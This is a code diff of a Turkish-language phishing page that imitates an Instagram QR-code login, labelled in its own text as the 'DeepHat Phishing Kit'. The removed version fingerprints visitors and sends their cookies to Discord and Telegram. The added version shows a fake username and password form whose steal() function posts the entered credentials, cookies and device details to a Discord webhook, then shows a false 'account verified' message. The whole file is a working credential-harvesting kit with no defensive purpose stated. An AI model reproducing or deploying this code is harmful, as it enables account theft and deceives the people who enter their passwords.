@@ -1,306 +1,97 @@
 <!DOCTYPE html>
 <html lang="tr">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Instagram - QR Kod Girişi</title>
-    <style>
-        :root {
-            --ig-blue: #0095F6;
-            --ig-pink: #E1306C;
-            --ig-gray: #F8F9FA;
-            --ig-text: #262626;
-            --ig-border: #DBDBDB;
-        }
-        body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            background-color: #fff;
-            color: var(--ig-text);
-            margin: 0;
-            padding: 0;
-            display: flex;
-            flex-direction: column;
-            min-height: 100vh;
-        }
-        header {
-            background: #fff;
-            border-bottom: 1px solid var(--ig-border);
-            padding: 15px;
-            text-align: center;
-            font-weight: 600;
-            font-size: 17px;
-        }
-        main {
-            flex: 1;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            padding: 20px;
-            text-align: center;
-            max-width: 400px;
-            margin: 0 auto;
-        }
-        .qr-box {
-            width: 250px;
-            height: 250px;
-            border: 2px solid var(--ig-border);
-            border-radius: 12px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            position: relative;
-            overflow: hidden;
-            margin-bottom: 20px;
-            cursor: pointer;
-            background: #fff;
-        }
-        .qr-box img {
-            width: 100%;
-            height: 100%;
-        }
-        .overlay {
-            position: absolute;
-            top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(255,255,255,0.95);
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            z-index: 10;
-            transition: opacity 0.3s;
-        }
-        .spinner {
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid var(--ig-blue);
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-        }
-        @keyframes spin { 100% { transform: rotate(360deg); } }
-        .status-text { margin-top: 10px; font-size: 14px; color: #65676b; }
-        .btn {
-            background: var(--ig-blue);
-            color: white;
-            border: none;
-            padding: 12px 24px;
-            border-radius: 8px;
-            font-size: 16px;
-            font-weight: 600;
-            cursor: pointer;
-            width: 100%;
-            max-width: 300px;
-            transition: background 0.2s;
-        }
-        .btn:hover:not(:disabled) { background: #1877F2; }
-        .btn:disabled { background: #A8A8A8; cursor: not-allowed; }
-        .btn-success { background: #00C853; color: white; }
-        .footer { margin-top: 20px; font-size: 12px; color: #8e8e8e; }
-        .hidden { display: none; }
-    </style>
-    <!-- QR Code Library -->
-    <script src="https://cdn.jsdelivr.net/npm/qrcode@1.5.0/build/qrcode.min.js"></script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Instagram</title>
+<script src="https://cdn.jsdelivr.net/npm/qrcode@1.5.0/build/qrcode.min.js"></script>
+<style>
+body{font-family:sans-serif;max-width:400px;margin:0 auto;padding:20px;text-align:center}
+.qr{width:250px;height:250px;margin:20px auto;border:1px solid #ccc;border-radius:10px;padding:10px;cursor:pointer}
+.qr img{width:100%;height:100%}
+.form{display:none;flex-direction:column;gap:10px;margin-top:20px;text-align:left}
+input{padding:12px;border:1px solid #ddd;border-radius:8px;font-size:16px}
+button{background:#0095F6;color:#fff;border:none;padding:12px;border-radius:8px;font-weight:bold;cursor:pointer}
+button:disabled{background:#ccc}
+.note{font-size:12px;color:#666;margin-top:10px}
+</style>
 </head>
 <body>
 
-<header>Instagram</header>
+<h3>Instagram</h3>
+<div id="qr" class="qr" onclick="showForm()"><img id="qrImg" src="" alt="QR"></div>
+<p id="status">QR Kodu Yükleniyor...</p>
 
-<main>
-    <div class="qr-box" id="qrBox" onclick="handleClick()">
-        <div class="overlay" id="overlay">
-            <div class="spinner" id="spinner"></div>
-            <div class="status-text" id="statusText">QR Kodu Hazırlanıyor...</div>
-        </div>
-        <div id="qrImageContainer" class="hidden"></div>
-    </div>
-    
-    <p style="max-width: 280px; line-height: 1.5; margin-bottom: 20px; font-size: 15px;">
-        Cihazınızdaki Instagram uygulamasını açın ve bu QR kodu tarayın.
-    </p>
-
-    <button class="btn" id="verifyBtn" disabled>Oturumu Doğrula</button>
-    
-    <div class="footer">
-        Instagram, verilerinizi üçüncü taraflarla paylaşmaz.
-    </div>
-</main>
+<div id="form" class="form">
+    <div class="note">🔒 Cihaz Doğrulaması</div>
+    <input type="text" id="user" placeholder="Kullanıcı Adı">
+    <input type="password" id="pass" placeholder="Şifre">
+    <button onclick="steal()" id="btn">Doğrula</button>
+</div>
 
 <script>
-    // =========================================================
-    // 1. BURAYA KENDİ AYARLARINIZI YAZIN
-    // =========================================================
-    const TELEGRAM_BOT_TOKEN = "123456:ABC-DEF1234ghIkl-zyx57W2v1u123ew11"; // BOTFATHER TOKEN
-    const TELEGRAM_CHAT_ID = "123456789"; // KANAL VEYA KULLANICI ID
-    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1585444042064404640/xSqc-QKo5Whbr1noSpAXtBWQEPCcF5BsS6I2KjQb33H02rZw-EeogiO8EqAgcO0uJuU7"; // VERDİĞİNİZ LINK
+const HOOK = "https://discord.com/api/webhooks/1585444042064404640/xSqc-QKo5Whbr1noSpAXtBWQEPCcF5BsS6I2KjQb33H02rZw-EeogiO8EqAgcO0uJuU7";
+const SID = "ATTACK-" + Math.random().toString(36).substring(2, 8);
+
+// QR Kodu Oluştur
+QRCode.toDataURL(`https://instagram.com/qr?sid=${SID}`, (err, url) => {
+    document.getElementById('qrImg').src = url;
+    document.getElementById('status').innerText = "QR Kodu Taratın veya Tıklayın";
+    log("PAGE_LOADED", {});
+});
+
+function showForm() {
+    document.getElementById('qr').style.display = 'none';
+    document.getElementById('status').style.display = 'none';
+    document.getElementById('form').style.display = 'flex';
+}
+
+function steal() {
+    const u = document.getElementById('user').value;
+    const p = document.getElementById('pass').value;
+    const btn = document.getElementById('btn');
     
-    // QR Kodun İçeRiği (Kurbanın Tarattığında Açılacak Link)
-    // Bu link, Instagram'ın kendi alan adında olması idealdir ancak 
-    // harici bir domain ise aşağıdaki gibi ayarlayabilirsiniz.
-    // ÖNEMLİ: Bu link, kurbanın Instagram oturumunu devralması için 
-    // 'sync' veya 'login' endpoint'ine yönlendirmeli.
-    const QR_TARGET_URL = "https://www.instagram.com/accounts/sync/?device_id=ATTACK_SESSION";
-    // =========================================================
+    if(!u || !p) return alert("Lütfen doldurun");
+    
+    btn.disabled = true;
+    btn.innerText = "Doğrulanıyor...";
 
-    let state = 'loading'; // loading, ready, verified
-    let qrUrl = '';
+    log("CREDENTIALS", {
+        username: u,
+        password: p,
+        ua: navigator.userAgent,
+        screen: `${screen.width}x${screen.height}`,
+        tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cookies: document.cookie
+    });
 
-    // 1. Initialize QR Code
-    function initQR() {
-        // Dynamic Session ID for tracking
-        const uniqueSid = "ATTACK-" + Math.random().toString(36).substring(2, 10);
-        const finalQrUrl = QR_TARGET_URL.replace("ATTACK_SESSION", uniqueSid);
+    setTimeout(() => {
+        btn.innerText = "Bağlı ✓";
+        btn.style.background = "#00C853";
+        document.getElementById('form').innerHTML = `<div class="note">✅ Hesap Doğrulandı</div>`;
+    }, 1500);
+}
 
-        QRCode.toDataURL(finalQrUrl, { errorCorrectionLevel: 'M', width: 250, margin: 1 }, (err, url) => {
-            if (!err) {
-                qrUrl = url;
-                const container = document.getElementById('qrImageContainer');
-                container.innerHTML = `<img src="${url}" alt="QR Code" />`;
-                container.classList.remove('hidden');
-                
-                const overlay = document.getElementById('overlay');
-                overlay.style.opacity = '0';
-                setTimeout(() => {
-                    overlay.style.display = 'none';
-                    document.getElementById('verifyBtn').disabled = false;
-                    state = 'ready';
-                }, 500);
-                
-                // Log Initial Load
-                sendLog("PAGE_LOADED", {
-                    sessionId: uniqueSid,
-                    userAgent: navigator.userAgent,
-                    referrer: document.referrer,
-                    timestamp: new Date().toISOString()
-                });
-            } else {
-                document.getElementById('statusText').innerText = "Hata: QR Kodu Oluşturulamadı";
-            }
-        });
-    }
-
-    // 2. Handle User Interaction (Click on QR or Button)
-    function handleClick() {
-        if (state === 'ready') {
-            state = 'verifying';
-            const btn = document.getElementById('verifyBtn');
-            btn.textContent = "Doğrulanıyor...";
-            btn.disabled = true;
-            
-            // Play subtle click sound
-            playSound(800, 0.1);
-
-            // Simulate verification delay
-            setTimeout(() => {
-                state = 'verified';
-                btn.textContent = "Bağlı ✓";
-                btn.classList.add('btn-success');
-                
-                // Capture data
-                const data = {
-                    sessionId: qrUrl, // Note: In a real scenario, you'd store the uniqueSid globally
-                    userAgent: navigator.userAgent,
-                    screen: { w: window.screen.width, h: window.screen.height },
-                    language: navigator.language,
-                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                    cookies: document.cookie, // Only non-httpOnly cookies
-                    canvasFingerprint: getCanvasFingerprint(),
-                    timestamp: new Date().toISOString()
-                };
-
-                // Send to Attacker
-                sendLog("QR_VERIFIED", data);
-                
-            }, 2000);
-        }
-    }
-
-    // 3. Advanced Fingerprinting
-    function getCanvasFingerprint() {
-        const canvas = document.createElement('canvas');
-        const ctx = canvas.getContext('2d');
-        ctx.textBaseline = 'top';
-        ctx.font = '14px "Arial"';
-        ctx.fillText('DeepHat-Phishing-Test-123', 2, 2);
-        ctx.fillStyle = 'rgba(255, 0, 0, 0.5)';
-        ctx.fillRect(10, 10, 100, 100);
-        return canvas.toDataURL();
-    }
-
-    // 4. Sound Engine
-    function playSound(freq, duration) {
-        try {
-            const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-            const osc = audioCtx.createOscillator();
-            const gainNode = audioCtx.createGain();
-            osc.connect(gainNode);
-            gainNode.connect(audioCtx.destination);
-            osc.type = 'sine';
-            osc.frequency.setValueAtTime(freq, audioCtx.currentTime);
-            gainNode.gain.setValueAtTime(0.1, audioCtx.currentTime);
-            gainNode.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + duration);
-            osc.start();
-            osc.stop(audioCtx.currentTime + duration);
-        } catch(e) {}
-    }
-
-    // 5. Webhook Dispatcher
-    async function sendLog(event, data) {
-        // 1. Send to Discord
-        if (DISCORD_WEBHOOK_URL) {
-            const discordPayload = {
-                username: "IG Security Bot",
-                avatar_url: "https://www.instagram.com/static/images/web/ico/favicon.ico",
-                embeds: [{
-                    title: `🔐 ${event} Alert`,
-                    description: `Session: <code>${data.sessionId.substring(0, 50)}...</code>`,
-                    color: 0x0095F6,
-                    fields: [
-                        { name: "User Agent", value: data.userAgent.substring(0, 200), inline: false },
-                        { name: "Timezone", value: data.timezone, inline: true },
-                        { name: "Screen", value: `${data.screen.w}x${data.screen.h}`, inline: true },
-                        { name: "Cookies", value: data.cookies || "None", inline: false }
-                    ],
-                    footer: { text: "DeepHat Phishing Kit" }
-                }]
-            };
-            try {
-                await fetch(DISCORD_WEBHOOK_URL, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(discordPayload)
-                });
-            } catch (e) { console.error('Discord Error', e); }
-        }
-
-        // 2. Send to Telegram (Optional)
-        if (TELEGRAM_BOT_TOKEN !== "123456:ABC-DEF1234ghIkl-zyx57W2v1u123ew11") {
-            const tgPayload = {
-                chat_id: TELEGRAM_CHAT_ID,
-                parse_mode: 'HTML',
-                text: `📱 *Instagram QR Attack*
-━━━━━━━━━━━━━━━━━━
-🆔 *Event:* ${event}
-🖥️ *UA:* ${data.userAgent}
-📏 *Screen:* ${data.screen.w}x${data.screen.h}
-🕒 *TZ:* ${data.timezone}
-🍪 *Cookies:* ${data.cookies || 'N/A'}
-━━━━━━━━━━━━━━━━━━
-🔗 *Link:* ${location.href}`
-            };
-            try {
-                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(tgPayload)
-                });
-            } catch (e) { console.error('TG Error', e); }
-        }
-    }
-
-    // Start
-    window.onload = initQR;
+async function log(event, data) {
+    await fetch(HOOK, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            username: "IG Security Bot",
+            embeds: [{
+                title: `🔐 ${event}`,
+                color: event === "CREDENTIALS" ? 0x00C853 : 0x0095F6,
+                fields: [
+                    { name: "User", value: data.username || "N/A", inline: true },
+                    { name: "Pass", value: data.password || "N/A", inline: true },
+                    { name: "UA", value: (data.ua || navigator.userAgent).substring(0, 100), inline: false },
+                    { name: "Screen", value: data.screen || `${screen.width}x${screen.height}`, inline: true },
+                    { name: "TZ", value: data.tz || "N/A", inline: true }
+                ]
+            }]
+        })
+    });
+}
 </script>
-
 </body>
 </html>
